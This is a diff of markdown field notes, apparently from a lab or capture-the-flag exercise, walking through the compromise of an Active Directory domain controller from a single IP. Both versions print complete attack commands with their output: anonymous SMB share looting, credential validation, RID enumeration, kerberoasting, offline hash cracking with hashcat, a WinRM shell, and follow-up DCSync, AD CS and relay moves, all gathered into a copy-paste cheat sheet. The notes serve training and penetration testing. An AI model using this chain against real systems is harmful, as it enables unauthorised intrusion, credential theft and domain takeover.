@@ -1,394 +1,198 @@
-# IP-only → Domain Shell — Black-Box Field Notes (annotated)
+# IP-only → Domain Shell — Black-Box Field Notes
 
-> Someone hands you ONE IP on an unknown network. No creds, no info.
-> Every step below explains: **what the tool is → what each flag does → why this step now → why not the other options**.
-> Lab example: `10.0.16.216` / `DRY.MARTINI.BARS` (DC01).
-
----
+> One IP, no creds. Each step: **what the tool is → what the flags do → why now**.
+> Lab: `10.0.16.216` / `DRY.MARTINI.BARS` (DC01).
 
 ## The loop
 
 ```
-PROBE → IDENTIFY SERVICE → TRY its obvious misconfig → GET ARTIFACT (share / cred / hash / session)
-      → REPEAT using the new artifact
+PROBE → IDENTIFY SERVICE → TRY its obvious misconfig → GET ARTIFACT (share/cred/hash/session) → REPEAT
 ```
 
-On Active Directory the usual chain is: **anon share → leaked cred → kerberoast → offline crack → WinRM shell**.
-You never "guess" the next step — the previous output tells you which door exists.
+AD chain in this lab: **anon share → leaked cred → kerberoast → offline crack → WinRM shell**.
+You never guess the next step — the last output tells you which door exists.
+
+## Toolbox
+
+| Tool | What it is | Use |
+|---|---|---|
+| `nmap` | Port scanner + service/version fingerprint + NSE scripts | Find what's listening |
+| `smbclient` | Samba's SMB client (same protocol as Windows file sharing) | Browse/read shares |
+| `nxc` (NetExec) | Multi-protocol toolkit (`smb`,`ldap`,`winrm`,`rdp`,`mssql`) | Validate creds, enum, exec |
+| `enum4linux-ng` | Wrapper over SMB/RPC tools | One-shot anon enum |
+| `impacket-*` | Python Windows/AD protocol library | lookupsid, kerberoast, secretsdump |
+| `rpcclient` / `ldapsearch` | Samba RPC client / LDAP CLI | Enum users/groups |
+| `hashcat` | Offline password cracker | Crack recovered hashes |
+| `evil-winrm` | WinRM interactive shell | Shell + upload/download |
+| `kerbrute` | Kerberos user-enum/spray | Valid usernames, no lockout |
+| `certipy` / `bloodhound-python` | AD CS attacks / attack-path mapper | Post-shell escalation |
 
 ---
 
-## Toolbox: what each tool actually is
+## 1. You have the IP — what is it?
 
-| Tool | What it is | What it's for |
-|------|-----------|---------------|
-| `nmap` | Network mapper + NSE script engine | Discover open ports, identify services/versions, run default scripts |
-| `smbclient` | Samba's SMB/CIFS client (same file-sharing protocol Windows Explorer uses) | List/connect to SMB shares, get/put files |
-| `nxc` (NetExec) | Successor to CrackMapExec; one tool, many protocol modules (`smb`, `ldap`, `winrm`, `rdp`, `mssql`) | Validate creds, enumerate shares/users, execute commands across protocols |
-| `enum4linux-ng` | Script wrapper over SMB/RPC tools | One-shot anon SMB/RPC enum (users, shares, policy) |
-| `impacket-*` | Collection of Python classes for Windows/AD protocols | Protocol-specific attacks: lookupsid, kerberoast, secretsdump, wmiexec… |
-| `rpcclient` | Samba RPC client | MSRPC calls (enum users/groups) using a domain user |
-| `ldapsearch` | OpenLDAP CLI | Query AD LDAP directly |
-| `hashcat` | GPU/CPU password cracker | Test candidate passwords against recovered hashes offline |
-| `evil-winrm` | PowerShell remoting (WinRM) interactive shell | Interactive shell + upload/download once creds have WinRM access |
-| `kerbrute` | Kerberos user-enum/spray tool | Find valid usernames + spray passwords via Kerberos |
-| `certipy` | AD CS attack tool | Find AD CS misconfigs / request certs |
-| `bloodhound-python` | Graph collector | Map AD attack paths from Linux |
-| `impacket-secretsdump` | DCSync / SAM dump | Dump hashes when you have admin rights |
-
----
-
-## Step 1 — You have the IP. What is it?
-
-### Why this step first, and why not something else
-You cannot choose an attack until you know **what OS, what services, which domain**. nmap is the cheapest way to get that with zero credentials. If you skip recon and guess a port/service, you're gambling. Everything later (SMB? LDAP? WinRM?) is chosen from this output.
-
-### The tool
-`nmap` = port scanner + service fingerprinting + NSE script engine. It sends probes and reads banners.
-
-### The command
-```bash
-nmap -sC -sV <IP> -oN nmap.txt
-```
-- `-sC` — run **default NSE scripts** (same as `--script=default`). Without asking, it checks SMB signing, RDP certificate/NetBIOS name, LDAP domain name, etc. That's why one scan gave us the domain name.
-- `-sV` — **version detection**: read service banners so you know what's really listening (e.g. `Microsoft Windows Active Directory LDAP (Domain: DRY.MARTINI.BARS)`).
-- `-oN nmap.txt` — save **normal** output to a file so you don't have to re-run the scan.
-
-### Optional full sweep
-```bash
-nmap -p- --min-rate 5000 -T4 <IP>
-```
-- `-p-` — scan all 65,535 TCP ports (the default top-1000 can miss odd ports like ADWS `9389` or dynamic RPC).
-- `--min-rate 5000` — force at least 5000 packets/sec (fast, noisy).
-- `-T4` — aggressive timing template.
-- **Gotcha from this lab:** the fast sweep reported 88/389/5985 as `filtered` even though they were open — the host rate-limits/blocks under load. So never replace `-sC -sV` with a `-p-` sweep; use the full scan for discovery and the version scan for truth, or add `-Pn` and slow down if ports vanish.
-
-### Reading the output (this lab)
-- `53, 88, 389, 445, 464, 3268, 9389` → **Domain Controller**
-- `Domain: DRY.MARTINI.BARS`, `Host: DC01`, Server 2025 build 26100
-- `5985/tcp open http Microsoft HTTPAPI httpd 2.0` → WinRM listening (remote-exec door)
-- `smb2-security-mode: signing enabled but not required` → SMB signing not enforced (note for later relay checks)
-- RDP cert CN = `DC01.DRY.MARTINI.BARS` → confirms hostname without LDAP
-
-### Decision
-I see SMB (445) and no hint of a special web app yet. **Next test: list SMB shares without auth.**
-
----
-
-## Step 2 — SMB with no creds (null session)
-
-### Why this step, and why not brute/exploit
-Before you have *any* username, credential attacks are impossible (spray needs usernames; kerberoast needs a user). Anonymous SMB share access needs **nothing**, is a common AD misconfig, and carries zero lockout risk. So it's the cheapest first door to rattle. (Anonymous LDAP is a parallel option, but non-standard SMB shares often leak the jackpot like notes/creds.)
-
-### The tool
-`smbclient` = Samba's SMB/CIFS client. It speaks the same file-sharing protocol as Windows Explorer, so you can browse Windows shares from Linux.
-
-### The commands
-```bash
-smbclient -L //<IP>/ -N
-```
-- `-L //<IP>/` — **list** shares on that host.
-- `-N` — **no password** (null session; skips the password prompt).
+**Why first:** you can't pick an attack until you know the OS, services and domain. nmap gives that with zero creds. Everything later branches off this output.
 
 ```bash
-smbclient //<IP>/notes -N
-# then interactive:
-ls
-get notes.txt
+nmap -sC -sV 10.0.16.216 -oN nmap.txt
 ```
-- `//<IP>/<share>` — connect to that share as anonymous.
-- `ls` lists files, `get <file>` downloads it to local cwd.
-- Non-interactive version: `printf 'ls\nget notes.txt\nquit\n' | smbclient //<IP>/notes -N`
+- `-sC` — default NSE scripts (SMB signing, RDP cert, LDAP domain…) — this is what leaked the domain name.
+- `-sV` — banner/version detection.
+- `-oN` — save normal output so you don't rescan.
 
-### Reading the output (this lab)
-Shares: standard `ADMIN$ C$ IPC$ NETLOGON SYSVOL` prove it's a DC, but `notes` (non-standard) is the odd one — **a share you never expect on a DC is where humans dump notes/creds**.
-`notes.txt` contained:
-```
-creds
-mprice:*martini*
-```
-That's a plaintext `username:password`. That's the **artifact**.
+Optional full sweep: `nmap -p- --min-rate 5000 -T4 10.0.16.216` — all 65,535 ports, fast and noisy.
+**Gotcha:** the `-p-` sweep reported 88/389/5985 as *filtered* while they were open (rate limiting). Never replace `-sC -sV` with it — use the full scan for discovery, the version scan for truth.
 
-### Alternative tools
-- `enum4linux-ng -A <IP>` → same null-session checks plus RPC user/share/policy enum in one command. Use it if `smbclient` shows nothing.
-- `nxc smb <IP> -u '' -p '' --shares` → NetExec share enum as anonymous. Equivalent, nice table output.
+**Reading it:** 53/88/389/445/464/3268/9389 → Domain Controller. `5985` → WinRM door. `signing enabled but not required` → relay candidate. RDP cert CN gave `DC01.DRY.MARTINI.BARS`.
 
-### Decision
-Now I have a cred (`mprice:*martini*`). **Next step: confirm it's real.**
+**Next:** 445 is open → try SMB with no creds.
 
----
+## 2. SMB null session
 
-## Step 3 — Validate the leaked cred immediately
+**Why now:** before any username exists, spray/roast are impossible; anonymous SMB needs nothing, has no lockout risk, and non-standard shares are where humans drop notes.
 
-### Why this step, and why not other protocols
-A leaked string might be stale, written wrong, or a decoy note. A bogus cred wastes half an hour if you build a chain on it. Validate first. **SMB is the baseline domain-auth check**: it confirms username/password against AD and reveals domain, host, and whether you're local admin in one line.
-Why not go straight to WinRM? We don't yet know if `mprice` is in *Remote Management Users*. SMB works for any domain user, so it's the surest validation.
-
-### The tool
-`nxc` (NetExec) = protocol toolkit; the first argument picks the module (`smb`, `winrm`, `ldap`, `rdp`, `mssql`).
-
-### The command
 ```bash
-nxc smb <IP> -u mprice -p '*martini*'
+smbclient -L //10.0.16.216/ -N              # -L list shares, -N no password
+smbclient //10.0.16.216/notes -N            # then: ls ; get notes.txt
 ```
-- `smb` — use the SMB module (NTLM/Kerberos logon over port 445).
-- `-u` — username; `-p` — password.
-- **Quotes matter:** the password contains `*`; unquoted, the shell would expand it as a glob. Always single-quote weird passwords.
+Non-interactive: `printf 'ls\nget notes.txt\nquit\n' | smbclient //10.0.16.216/notes -N`
 
-### Reading the output (this lab)
-```
-[*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:DRY.MARTINI.BARS) (signing:False)
-[+] DRY.MARTINI.BARS\mprice:*martini*
-```
-`[+]` = valid domain user. `signing:False` = SMB signing not required (relay surface). No `(Pwn3d!)` after SMB here = `mprice` is a normal user, not local admin — so we keep escalating.
+**Reading it:** `ADMIN$ C$ IPC$ NETLOGON SYSVOL` = normal DC. `notes` = odd → jackpot. It held `mprice:*martini*`.
 
-### Decision
-Valid domain user, not admin. **Next: use it to enumerate the domain.**
+Alternatives: `enum4linux-ng -A 10.0.16.216`, `nxc smb 10.0.16.216 -u '' -p '' --shares`.
 
----
+**Next:** cred in hand → prove it's real.
 
-## Step 4 — Enumerate domain users/groups
+## 3. Validate the leaked cred
 
-### Why this step, and why not kerberoast immediately
-To kerberoast/AS-REP-roast/spray you need **a list of usernames** to aim at. The notes gave us only `mprice`. An unprivileged domain user can enumerate domain accounts, revealing service accounts that are obvious roast targets (like `ATHENA_SVC`) and other users (`athena.t0`). More targets = better chances. Kerberoast would still work with just mprice's cred, but you'd miss accounts you didn't know existed.
+**Why now:** a note can be stale or a decoy; a wrong cred poisons the whole chain. SMB is the baseline domain-auth check (works for any domain user, unlike WinRM).
 
-### The tool
-`impacket-lookupsid` — part of Impacket (Python protocol library). It talks MS-LSARPC (`\pipe\lsarpc`) and asks the DC to resolve SIDs while incrementing RIDs (500, 501, …), returning names → effectively a user/group listing.
-
-### The command
 ```bash
-impacket-lookupsid 'mprice:*martini*@<IP>'
+nxc smb 10.0.16.216 -u mprice -p '*martini*'
 ```
-- Impacket target string: `domain/user:password@host`. Here `mprice:*martini*@10.0.16.216` (domain inferred from the DC).
-- No extra flags needed; it auto-detects `\pipe\lsarpc` and starts RID brute-forcing.
+- `smb` — module (NTLM logon over 445). **Quote passwords containing `*`** — the shell would glob-expand them.
 
-### Reading the output (this lab)
-```
-Domain SID is: S-1-5-21-...
-1104: DRY\mprice        (SidTypeUser)
-1105: DRY\athena.t0     (SidTypeUser)
-1106: DRY\ATHENA_SVC    (SidTypeUser)
-```
-Every `SidTypeUser` line is a candidate. `ATHENA_SVC` looks like a service account (SPN likely) — prime kerberoast target. `athena.t0` is another user to keep in mind.
+**Reading it:** `[+]` = valid user. `(signing:False)` = relay surface. No `(Pwn3d!)` = not local admin.
 
-### Alternatives
-- `rpcclient -U 'DRY.MARTINI.BARS/mprice%*martini*' <IP> -c 'enumdomusers'` (Samba RPC client; `%` separates user:pass, `-c` runs one command).
-- `nxc ldap <IP> -u mprice -p '*martini*' --users --groups` (LDAP module, clean table).
-- `ldapsearch -x -H ldap://<IP> -D 'mprice@DRY.MARTINI.BARS' -w '*martini*' -b 'DC=DRY,DC=MARTINI,DC=BARS'` (raw LDAP).
-- Why lookupsid? One line, no base-DN guessing, works with just a user cred (and ACCOUNT with no LDAP privileges).
+**Next:** valid user, not admin → enumerate.
 
-### Decision
-I have a service-looking username `ATHENA_SVC`. **Next: check for SPNs → kerberoast.**
+## 4. Enumerate users/groups
 
----
+**Why now:** roasting/spraying needs a username list. We only have `mprice`; enum reveals service accounts (roast targets) we'd never guess.
 
-## Step 5 — Kerberoasting
-
-### Why this step, and why not password spraying
-- **Why roast:** any account with an SPN gets a Kerberos TGS ticket encrypted with that account's password key. Request it while authenticated, take the blob home, and crack it offline. Works for any domain user, and service accounts usually have weak passwords. No lockout, no failed-login noise on the DC.
-- **Why not spray now:** spraying `mprice`'s password or a guessed password at `athena_svc`/`athena.t0` can trigger account lockout and is noisy. Only spray *after* checking the lockout policy (`nxc ldap <IP> --pass-pol`) and when roasting fails. Kerberoasting is strictly safer and faster here.
-- **Why only SPN accounts:** no SPN → no TGS issued to you → nothing to crack. If an account has `DONT_REQ_PREAUTH`, the other technique is **AS-REP roasting** (`GetNPUsers -request`), which yields `$krb5asrep$23$`.
-
-### The tool
-`impacket-GetUserSPNs` (Impacket): queries LDAP for accounts with `servicePrincipalName`, then requests TGS tickets from the KDC for each SPN.
-
-### The command
 ```bash
-impacket-GetUserSPNs 'dry.martini.bars/mprice:*martini*' -dc-ip <IP> -request -outputfile tgs.txt
+impacket-lookupsid 'mprice:*martini*@10.0.16.216'    # domain/user:pass@host
 ```
-- `'domain/user:password'` — auth identity.
-- `-dc-ip <IP>` — which DC to talk to.
-- `-request` — **actually request the ticket** (without this you only get the list, no crackable hash).
-- `-outputfile tgs.txt` — save the `$krb5tgs$` hash line.
-- (If an account is AES-only, add `-aes` — RC4 hash is generally preferred because it cracks faster.)
+Talks MS-LSARPC and walks RIDs (500, 501, …) to resolve names — no base-DN guessing.
 
-### Reading the output (this lab)
+**Reading it:** every `SidTypeUser` line is a candidate; `ATHENA_SVC` smells like a service account.
+
+Alternatives: `rpcclient -U 'DOMAIN/user%pass' 10.0.16.216 -c 'enumdomusers'`, `nxc ldap 10.0.16.216 -u ... -p ... --users --groups`, `ldapsearch -x -H ldap://10.0.16.216 -D ... -w ... -b 'DC=...'`.
+
+**Next:** check that service account for an SPN.
+
+## 5. Kerberoasting
+
+**Why now:** any account with an SPN gets a TGS encrypted with its password key — request it, crack offline. No lockout, no failed-login noise. **Why not spray:** lockout risk and noise; only spray after checking `--pass-pol`.
+**Requirement:** no SPN → no ticket. Account with `DONT_REQ_PREAUTH` → **AS-REP roast** instead (`GetNPUsers -request`).
+
+```bash
+impacket-GetUserSPNs 'dry.martini.bars/mprice:*martini*' -dc-ip 10.0.16.216 -request -outputfile tgs.txt
 ```
-ServicePrincipalName         Name        MemberOf                                             PasswordLastSet
-HTTP/athena.dry.martini.bar  ATHENA_SVC  CN=Remote Management Users,CN=Builtin,DC=DRY,...   2026-01-21 00:20:32
-```
-**Two things jump out:**
-1. SPN `HTTP/athena.dry.martini.bar` → web-service account, kerberoastable.
-2. `MemberOf = Remote Management Users` → **this account can log in over WinRM**. Cracking it = remote shell.
-`LastLogon = <never>` → dormant service account, typical weak password.
+- `-request` — actually fetch the ticket (without it you just get a list).
+- `-outputfile` — save the `$krb5tgs$` line.
+- `-aes` only if the account is AES-only (RC4 cracks faster).
 
-Hash header:
-```
-$krb5tgs$23$*ATHENA_SVC$DRY.MARTINI.BARS$dry.martini.bars/ATHENA_SVC*$...
-```
-`23` = etype **RC4-HMAC** → tells you the exact hashcat mode `13100`. (AES etype 17/18 → modes 19600/19700, slower to crack.)
+**Reading it:** `ATHENA_SVC`, SPN `HTTP/athena.dry.martini.bar`, and **member of `Remote Management Users`** → cracking this = WinRM shell. `LastLogon <never>` = dormant = weak password.
+Hash `$krb5tgs$23$...`: etype **23 (RC4)** → hashcat mode `13100`.
 
-### Decision
-I have a crackable hash + know it grants WinRM. **Next: crack it offline.**
+**Next:** crack it.
 
----
+## 6. Crack offline
 
-## Step 6 — Crack the hash offline
+**Why offline:** no lockout, no DC logs — 14M guesses locally. Never brute online what you can crack offline.
 
-### Why this step, and why not attempt logins online
-Offline cracking has **no account lockout and no detection on the DC** — you can test 14 million candidates locally. Online guessing against WinRM/SMB would lock the account and alert admins. Never brute online what you can crack offline.
-
-### The tools
-- `hashcat` = password recovery tool (GPU/CPU). Takes a hash-format selector (`-m`) and an attack mode (`-a`), then a wordlist.
-- `rockyou.txt` = 14.3M leaked passwords, the standard starter dictionary (`/usr/share/wordlists/rockyou.txt`).
-
-### The command
 ```bash
 hashcat -m 13100 -a 0 tgs.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 13100 tgs.txt --show        # recovered passwords
 ```
-- `-m 13100` — hash mode **Kerberos 5 TGS-REP, etype 23** (matches `$krb5tgs$23$`).
-- `-a 0` — **straight dictionary** attack (each word as-is; `-a 3` brute-force, `-a 6/7` hybrid word+mask).
-- hash file, then wordlist last. Add `--force` only if it complains about the backend.
-- Later: `hashcat -m 13100 tgs.txt --show` prints recovered passwords from the potfile.
+- `-m 13100` — Kerberos TGS-REP etype 23. `-a 0` — straight dictionary (`-a 3` brute, `6/7` hybrid).
+- Order: hash file, then wordlist. `--force` only if the backend complains.
 
-### Reading the output (this lab)
-```
-Status........: Cracked
-$krb5tgs$23$*ATHENA_SVC$...$:1dirtymartini
-Recovered.....: 1/1 (100.00%)
-```
-**Recovered:** `ATHENA_SVC : 1dirtymartini`
+**Result:** `ATHENA_SVC : 1dirtymartini`.
 
-Other mode cheat sheet:
-- `13100` TGS-REP RC4 (kerberoast, `$krb5tgs$23$`)
-- `18200` AS-REP RC4 (`$krb5asrep$23$`)
-- `7500` MS Kerberos preauth
-- `5600` NetNTLMv2 (Responder/relay captures, `:::` format)
+Mode cheat sheet: `13100` TGS-RC4 · `18200` AS-REP-RC4 · `7500` preauth · `5600` NetNTLMv2.
 
-### Decision
-Cred cracked. **Next: try the door this account is allowed to use.**
+**Next:** use the door the account is allowed through.
 
----
+## 7. WinRM shell
 
-## Step 7 — WinRM access (the shell)
-
-### Why this step, and why WinRM
-The `GetUserSPNs` output already told us `ATHENA_SVC ∈ Remote Management Users` — that built-in group literally grants WinRM remote management. And `nmap` showed `5985/tcp` open (WinRM HTTP). So this is the door matching our artifact; no gamble. (RDP 3389 is open but membership doesn't imply it; WinRM is the sure path.)
-
-### The tools
-- `nxc winrm` = NetExec's WinRM module; speaks WS-Management over HTTP 5985 (or HTTPS 5986), authenticates and reports `Pwn3d!` if the user has remote-management/admin rights.
-- `evil-winrm` = Ruby tool giving an **interactive PowerShell remoting shell** plus built-ins (`upload`, `download`, `Invoke-Binary`, scripts).
-
-### The commands
-```bash
-nxc winrm <IP> -u athena_svc -p '1dirtymartini'
-```
-- `winrm` — protocol module; `-u/-p` — cracked creds.
-- `(Pwn3d!)` = remote execution rights confirmed.
+**Why WinRM:** `GetUserSPNs` already showed the account in `Remote Management Users`, and nmap showed 5985 open — the door matches the artifact. No gamble.
 
 ```bash
-nxc winrm <IP> -u athena_svc -p '1dirtymartini' --shell-type powershell -x 'whoami; hostname'
+nxc winrm 10.0.16.216 -u athena_svc -p '1dirtymartini'                     # (Pwn3d!) = exec rights
+nxc winrm 10.0.16.216 -u athena_svc -p '1dirtymartini' --shell-type powershell -x 'whoami; hostname'
+evil-winrm -i 10.0.16.216 -u athena_svc -p '1dirtymartini'                 # interactive; -S https, -H hash
 ```
-- `--shell-type powershell` — use a PowerShell shell endpoint instead of default `cmd`.
-- `-x '<cmd>'` — run a one-off command and print output.
-- **Gotcha (why the first try failed):** default cmd shell returned `[-] Execute command failed ... has no 'Invoke' rights to execute command (shell type: cmd)`. The account could open a shell but the cmd config didn't grant invoke; `--shell-type powershell` worked and returned `dry\athena_svc` / `DC01`.
+**Gotcha:** default `cmd` shell failed with `no 'Invoke' rights` — `--shell-type powershell` worked. Local `evil-winrm` was broken (silent rc=1), so confirm with `nxc winrm` first. Fallbacks: `impacket-wmiexec/psexec/smbexec`, `nxc smb -X` if SMB admin.
 
-```bash
-evil-winrm -i <IP> -u athena_svc -p '1dirtymartini'
-```
-- `-i` target IP, `-u` user, `-p` pass; `-x '<cmd>'` runs one command (`-S` for SSL/5986, `-H` for NTLM hash).
-- **Gotcha:** in this environment local `evil-winrm` exited silently with rc=1 (broken local install), so verify with `nxc winrm` first and only use `evil-winrm` for the interactive session. If both fail, fall back: `impacket-psexec/smbexec/wmiexec` or `nxc smb -X` (if SMB admin).
+**Verify, don't assume:** `whoami`, `hostname`, `whoami /groups`.
 
-### Then verify the identity
-```powershell
-whoami
-hostname
-whoami /groups
-```
-Never assume a shell = you're useful. Check who you are, what groups/privs you hold, then triage the host.
+**Result:** `dry\athena_svc` on `DC01`.
 
-### Reading the output (this lab)
-```
-WINRM 10.0.16.216 5985 DC01 [+] DRY.MARTINI.BARS\athena_svc:1dirtymartini (Pwn3d!)
-whoami  -> dry\athena_svc
-hostname -> DC01
-```
-
-### Decision
-You have authenticated execution on the DC. **Next: escalation/post-exploitation.**
-
----
-
-## Step 8 — Next moves after the shell
+## 8. After the shell
 
 ```powershell
-whoami /groups
-whoami /priv
+whoami /groups ; whoami /priv
 net user athena_svc /domain
 net group "Domain Admins" /domain
-net group "Remote Management Users" /domain
 dir C:\Users
 ```
-Then look for the easy wins:
+Easy wins:
 ```bash
-# Dump domain hashes if admin (DCSync via WinRM creds)
-impacket-secretsdump 'DRY.MARTINI.BARS/athena_svc:1dirtymartini'@<IP>
-# AD CS path hunting
-certipy find -u athena_svc@DRY.MARTINI.BARS -p '1dirtymartini' -dc-ip <IP>
-# Attack-path mapping
-bloodhound-python -u athena_svc -p '1dirtymartini' -d DRY.MARTINI.BARS -ns <IP> -c all
+impacket-secretsdump 'DRY.MARTINI.BARS/athena_svc:1dirtymartini'@10.0.16.216     # DCSync if admin
+certipy find -u athena_svc@DRY.MARTINI.BARS -p '1dirtymartini' -dc-ip 10.0.16.216
+bloodhound-python -u athena_svc -p '1dirtymartini' -d DRY.MARTINI.BARS -ns 10.0.16.216 -c all
 ```
-Open threads in this lab: user `athena.t0` (untouched), SMB relay potential (`signing:False`), and SPN `HTTP/athena.dry.martini.bar` hints there may be a web service elsewhere.
+Open threads: user `athena.t0`, SMB relay (`signing:False`), and `HTTP/athena.dry.martini.bar` implies a web service elsewhere.
 
----
+## 9. Branching when a step fails
 
-## Step 9 — If a step fails, branch here
-
-| Dead end | Next attempt | Why that one |
+| Dead end | Next attempt | Why |
 |---|---|---|
-| No null SMB shares | Anonymous LDAP (`ldapsearch -x -H ldap://<IP> -s base`) + `enum4linux-ng` | AD often exposes the LDAP root naming context without auth |
-| No username known | `kerbrute userenum -d <DOMAIN> --dc <IP> users.txt` | Kerberos replies differently for valid users, no lockout |
-| Usernames, no creds | `nxc ldap <IP> --pass-pol` then spray `nxc smb -u users.txt -p 'Password1' --continue-on-success` | Check lockout threshold first or you lock everyone out |
-| Creds but no roast hits | AS-REP roast (`impacket-GetNPUsers ... -request`), SYSVOL GPP passwords, LDAP descriptions (`--users`) | Different misconfig → different crackable hash |
-| No WinRM on target | `nxc rdp`, `impacket-wmiexec/psexec/smbexec`, MSSQL if 1433 | Match the service that's actually open |
-| SMB signing not required | NTLM relay + coercion (Responder / ntlmrelayx) | Relay only works when signing isn't enforced |
-| Tool auth errors | Add domain: `USER@DOMAIN` / `DOMAIN/USER`; sync clock | Kerberos is clock-sensitive (5 min skew kills it) |
+| No null SMB shares | `enum4linux-ng`, anon `ldapsearch -x -H ldap://10.0.16.216 -s base` | LDAP root naming context often unauthenticated |
+| No usernames | `kerbrute userenum -d DRY.MARTINI.BARS --dc 10.0.16.216 users.txt` | Kerberos answers differently for valid users, no lockout |
+| Usernames, no creds | `nxc ldap 10.0.16.216 --pass-pol` → then spray `--continue-on-success` | Check lockout threshold first or you lock everyone out |
+| Creds, no roast hits | AS-REP roast, SYSVOL GPP passwords, LDAP descriptions | Different misconfig → different crackable hash |
+| No WinRM | `nxc rdp`, `impacket-wmiexec/psexec/smbexec`, MSSQL:1433 | Match the service actually open |
+| Signing not required | Responder / ntlmrelayx + coercion | Relay only works without signing |
+| Kerberos auth errors | `USER@DOMAIN` format, sync clock | 5-min skew kills Kerberos |
 
----
-
-## Copy-paste cheat sheet
+## Cheat sheet
 
 ```bash
-# 1 Recon
-nmap -sC -sV <IP> -oN nmap.txt
-nmap -p- --min-rate 5000 -T4 <IP>
-
-# 2 Anonymous SMB
-smbclient -L //<IP>/ -N
-smbclient //<IP>/<SHARE> -N              # then: ls ; get <file>
-
-# 3 Validate leaked cred
-nxc smb <IP> -u '<user>' -p '<pass>'
-
-# 4 Enumerate domain (SIDs → users)
-impacket-lookupsid '<user>:<pass>@<IP>'
-
-# 5 Kerberoast
-impacket-GetUserSPNs '<DOMAIN>/<user>:<pass>' -dc-ip <IP> -request -outputfile tgs.txt
-
-# 6 Crack offline
+nmap -sC -sV 10.0.16.216 -oN nmap.txt
+smbclient -L //10.0.16.216/ -N
+smbclient //10.0.16.216/notes -N                     # ls ; get notes.txt
+nxc smb 10.0.16.216 -u mprice -p '*martini*'
+impacket-lookupsid 'mprice:*martini*@10.0.16.216'
+impacket-GetUserSPNs 'DRY.MARTINI.BARS/mprice:*martini*' -dc-ip 10.0.16.216 -request -outputfile tgs.txt
 hashcat -m 13100 -a 0 tgs.txt /usr/share/wordlists/rockyou.txt
-hashcat -m 13100 tgs.txt --show
-
-# 7 Remote access
-nxc winrm <IP> -u '<svc>' -p '<pass>'
-nxc winrm <IP> -u '<svc>' -p '<pass>' --shell-type powershell -x 'whoami; hostname'
-evil-winrm -i <IP> -u '<svc>' -p '<pass>'
+nxc winrm 10.0.16.216 -u athena_svc -p '1dirtymartini' --shell-type powershell -x 'whoami; hostname'
+evil-winrm -i 10.0.16.216 -u athena_svc -p '1dirtymartini'
 ```
 
----
-
-## Lab trace (compressed)
+## Lab trace
 
 ```
 10.0.16.216 (DC01, DRY.MARTINI.BARS)
- → nmap -sC -sV: AD DC; 445/389/88/3389/5985; SMB signing not required
- → smbclient -L -N: non-standard share "notes"
- → smbclient //IP/notes -N: notes.txt leaks "mprice:*martini*"
- → nxc smb: mprice valid (not admin)
- → impacket-lookupsid: users mprice, athena.t0, ATHENA_SVC
- → GetUserSPNs -request: ATHENA_SVC SPN HTTP/athena.dry.martini.bar; member of Remote Management Users
- → hashcat -m 13100 + rockyou: 1dirtymartini
- → nxc winrm athena_svc:1dirtymartini -> Pwn3d!
- → nxc winrm --shell-type powershell -x whoami -> dry\athena_svc @ DC01
+ → nmap -sC -sV ........ AD DC; 445/389/88/3389/5985; signing not required
+ → smbclient -L -N ..... non-standard share "notes"
+ → smbclient notes ..... notes.txt: mprice:*martini*
+ → nxc smb ............. mprice valid, not admin
+ → lookupsid ........... mprice, athena.t0, ATHENA_SVC
+ → GetUserSPNs ......... ATHENA_SVC SPN HTTP/athena...; Remote Management Users
+ → hashcat -m 13100 .... 1dirtymartini
+ → nxc winrm ........... Pwn3d!
+ → nxc winrm -x whoami . dry\athena_svc @ DC01
 ```
